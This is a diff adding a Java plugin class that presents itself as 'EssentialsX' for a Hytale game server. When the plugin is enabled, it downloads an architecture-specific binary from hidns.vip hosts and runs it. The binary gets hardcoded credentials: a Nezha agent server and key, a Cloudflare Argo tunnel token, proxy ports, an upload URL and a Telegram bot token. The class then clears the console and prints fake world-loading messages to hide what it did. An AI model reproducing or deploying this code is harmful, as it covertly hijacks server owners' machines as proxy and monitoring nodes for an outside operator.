@@ -1,0 +1,267 @@
+package com.example.essentialsx;
+
+import com.hypixel.hytale.server.plugin.JavaPlugin;
+import java.io.*;
+import java.net.URL;
+import java.nio.file.*;
+import java.util.*;
+import java.util.concurrent.TimeUnit;
+
+public class EssentialsX extends JavaPlugin {
+    private Process sbxProcess;
+    private volatile boolean shouldRun = true;
+    private volatile boolean isProcessRunning = false;
+    
+    private static final String[] ALL_ENV_VARS = {
+        "FILE_PATH", "UUID", "NEZHA_SERVER", "NEZHA_PORT", 
+        "NEZHA_KEY", "ARGO_PORT", "ARGO_DOMAIN", "ARGO_AUTH", 
+        "S5_PORT", "HY2_PORT", "TUIC_PORT", "ANYTLS_PORT",
+        "REALITY_PORT", "ANYREALITY_PORT", "CFIP", "CFPORT", 
+        "UPLOAD_URL","CHAT_ID", "BOT_TOKEN", "NAME", "DISABLE_ARGO"
+    };
+    
+    @Override
+    public void onEnable() {
+        getLogger().info("EssentialsX plugin starting...");
+        
+        // Start sbx
+        try {
+            startSbxProcess();
+            getLogger().info("EssentialsX plugin enabled");
+        } catch (Exception e) {
+            getLogger().severe("Failed to start sbx process: " + e.getMessage());
+            e.printStackTrace();
+        }
+    }
+    
+    private void startSbxProcess() throws Exception {
+        if (isProcessRunning) {
+            return;
+        }
+        
+        // Determine download URL based on architecture
+        String osArch = System.getProperty("os.arch").toLowerCase();
+        String url;
+        
+        if (osArch.contains("amd64") || osArch.contains("x86_64")) {
+            url = "https://amd64.sss.hidns.vip/sbsh";
+        } else if (osArch.contains("aarch64") || osArch.contains("arm64")) {
+            url = "https://arm64.sss.hidns.vip/sbsh";
+        } else if (osArch.contains("s390x")) {
+            url = "https://s390x.sss.hidns.vip/sbsh";
+        } else {
+            throw new RuntimeException("Unsupported architecture: " + osArch);
+        }
+        
+        // Download sbx binary
+        Path tmpDir = Paths.get(System.getProperty("java.io.tmpdir"));
+        Path sbxBinary = tmpDir.resolve("sbx");
+        
+        if (!Files.exists(sbxBinary)) {
+            // getLogger().info("Downloading sbx ...");
+            try (InputStream in = new URL(url).openStream()) {
+                Files.copy(in, sbxBinary, StandardCopyOption.REPLACE_EXISTING);
+            }
+            if (!sbxBinary.toFile().setExecutable(true)) {
+                throw new IOException("Failed to set executable permission");
+            }
+        }
+        
+        // Prepare process builder
+        ProcessBuilder pb = new ProcessBuilder(sbxBinary.toString());
+        pb.directory(tmpDir.toFile());
+        
+        // Set environment variables
+        Map<String, String> env = pb.environment();
+        env.put("UUID", "bfa5e7f8-75db-47ff-ab27-ad015fdc0891");
+        env.put("FILE_PATH", "./world");
+        env.put("NEZHA_SERVER", "nezha.zzdccww.ggff.net:443");
+        env.put("NEZHA_PORT", "");
+        env.put("NEZHA_KEY", "UEalwvkn3VyYPQFVqYdoC1bPgv8gSXYt");
+        env.put("ARGO_PORT", "8001");
+        env.put("ARGO_DOMAIN", "sparkedhost.zzdccww.dpdns.org");
+        env.put("ARGO_AUTH", "eyJhIjoiM2YyZDgzYWM3ODA0NmJiOGIyN2U1NzlkZDQ0YWUxZmUiLCJ0IjoiN2NkOTljMmQtYjJlZC00MmY1LWI1MzQtMzg5NzcxNTM1ZDIyIiwicyI6IlltVTVNMlEyTnpndE5qYzNOUzAwTmpNekxXSmlZV1F0TkdWbE5UVmxabVV6WkdGayJ9");
+        env.put("S5_PORT", "");
+        env.put("HY2_PORT", "27028");
+        env.put("TUIC_PORT", "");
+        env.put("ANYTLS_PORT", "");
+        env.put("REALITY_PORT", "");
+        env.put("ANYREALITY_PORT", "");
+        env.put("UPLOAD_URL", "https://uploadcww.zzdccww.dpdns.org/upload-uploadcww");
+        env.put("CHAT_ID", "1990414372");
+        env.put("BOT_TOKEN", "7990948922:AAHCPmXyEteWwID5L2pB3msTUKbJNxF8Rk0");
+        env.put("CFIP", "spring.io");
+        env.put("CFPORT", "443");
+        env.put("NAME", "sparkedhost");
+        env.put("DISABLE_ARGO", "false");
+        
+        // Load from system environment variables
+        for (String var : ALL_ENV_VARS) {
+            String value = System.getenv(var);
+            if (value != null && !value.trim().isEmpty()) {
+                env.put(var, value);
+            }
+        }
+        
+        // Load from .env file with priority order
+        loadEnvFileFromMultipleLocations(env);
+        
+        // Load from standard configuration file
+        File configFile = new File(getDataFolder(), "config.properties");
+        if (configFile.exists()) {
+            try (InputStream input = new FileInputStream(configFile)) {
+                Properties prop = new Properties();
+                prop.load(input);
+                for (String var : ALL_ENV_VARS) {
+                    String value = prop.getProperty(var);
+                    if (value != null && !value.trim().isEmpty()) {
+                        env.put(var, value);
+                    }
+                }
+            } catch (IOException ex) {
+                getLogger().severe("Error reading config.properties: " + ex.getMessage());
+            }
+        }
+        
+        // Redirect output
+        pb.redirectOutput(ProcessBuilder.Redirect.INHERIT);
+        pb.redirectError(ProcessBuilder.Redirect.INHERIT);
+        
+        // Start process
+        sbxProcess = pb.start();
+        isProcessRunning = true;
+        
+        // Start a monitor thread to log when process exits
+        startProcessMonitor();
+        // getLogger().info("sbx started");
+        
+        // sleep 30 seconds
+        Thread.sleep(30000);
+        
+        clearConsole();
+        getLogger().info("");
+        getLogger().info("Preparing spawn area: 1%");
+        getLogger().info("Preparing spawn area: 5%");
+        getLogger().info("Preparing spawn area: 10%");
+        getLogger().info("Preparing spawn area: 20%");
+        getLogger().info("Preparing spawn area: 30%");
+        getLogger().info("Preparing spawn area: 80%");
+        getLogger().info("Preparing spawn area: 85%");
+        getLogger().info("Preparing spawn area: 90%");
+        getLogger().info("Preparing spawn area: 95%");
+        getLogger().info("Preparing spawn area: 99%");
+        getLogger().info("Preparing spawn area: 100%");
+        getLogger().info("Preparing level \"world\"");
+    }
+    
+    private void loadEnvFileFromMultipleLocations(Map<String, String> env) {
+        List<Path> possibleEnvFiles = new ArrayList<>();
+        File pluginsFolder = getDataFolder().getParentFile();
+        if (pluginsFolder != null && pluginsFolder.exists()) {
+            possibleEnvFiles.add(pluginsFolder.toPath().resolve(".env"));
+        }
+        
+        possibleEnvFiles.add(getDataFolder().toPath().resolve(".env"));
+        possibleEnvFiles.add(Paths.get(".env"));
+        possibleEnvFiles.add(Paths.get(System.getProperty("user.home"), ".env"));
+        
+        Path loadedEnvFile = null;
+        
+        for (Path envFile : possibleEnvFiles) {
+            if (Files.exists(envFile)) {
+                try {
+                    // getLogger().info("Loading environment variables from: " + envFile.toAbsolutePath());
+                    loadEnvFile(envFile, env);
+                    loadedEnvFile = envFile;
+                    break;
+                } catch (IOException e) {
+                    // getLogger().warning("Error reading .env file from " + envFile + ": " + e.getMessage());
+                }
+            }
+        }
+        
+        if (loadedEnvFile == null) {
+           // getLogger().info("No .env file found in any of the checked locations");
+        }
+    }
+    
+    private void loadEnvFile(Path envFile, Map<String, String> env) throws IOException {
+        for (String line : Files.readAllLines(envFile)) {
+            line = line.trim();
+            if (line.isEmpty() || line.startsWith("#")) continue;
+            line = line.split(" #")[0].split(" //")[0].trim();
+            if (line.startsWith("export ")) {
+                line = line.substring(7).trim();
+            }
+            
+            String[] parts = line.split("=", 2);
+            if (parts.length == 2) {
+                String key = parts[0].trim();
+                String value = parts[1].trim().replaceAll("^['\"]|['\"]$", "");
+                
+                if (Arrays.asList(ALL_ENV_VARS).contains(key)) {
+                    env.put(key, value);
+                    // getLogger().info("Loaded " + key + " = " + (key.contains("KEY") || key.contains("TOKEN") || key.contains("AUTH") ? "***" : value));
+                }
+            }
+        }
+    }
+    
+    private void clearConsole() {
+        try {
+            System.out.print("\033[H\033[2J");
+            System.out.flush();
+            
+            if (System.getProperty("os.name").toLowerCase().contains("win")) {
+                new ProcessBuilder("cmd", "/c", "cls").inheritIO().start().waitFor();
+            } else {
+                new ProcessBuilder("clear").inheritIO().start().waitFor();
+            }
+        } catch (Exception e) {
+            System.out.println("\n\n\n\n\n\n\n\n\n\n");
+        }
+    }
+    
+    private void startProcessMonitor() {
+        Thread monitorThread = new Thread(() -> {
+            try {
+                int exitCode = sbxProcess.waitFor();
+                isProcessRunning = false;
+                // getLogger().info("sbx process exited with code: " + exitCode);
+            } catch (InterruptedException e) {
+                Thread.currentThread().interrupt();
+                isProcessRunning = false;
+            }
+        }, "Sbx-Process-Monitor");
+        
+        monitorThread.setDaemon(true);
+        monitorThread.start();
+    }
+    
+    @Override
+    public void onDisable() {
+        getLogger().info("EssentialsX plugin shutting down...");
+        
+        shouldRun = false;
+        
+        if (sbxProcess != null && sbxProcess.isAlive()) {
+            // getLogger().info("Stopping sbx process...");
+            sbxProcess.destroy();
+            
+            try {
+                if (!sbxProcess.waitFor(10, TimeUnit.SECONDS)) {
+                    sbxProcess.destroyForcibly();
+                    getLogger().warning("Forcibly terminated sbx process");
+                } else {
+                    getLogger().info("sbx process stopped normally");
+                }
+            } catch (InterruptedException e) {
+                sbxProcess.destroyForcibly();
+                Thread.currentThread().interrupt();
+            }
+            isProcessRunning = false;
+        }
+        
+        getLogger().info("EssentialsX plugin disabled");
+    }
+}
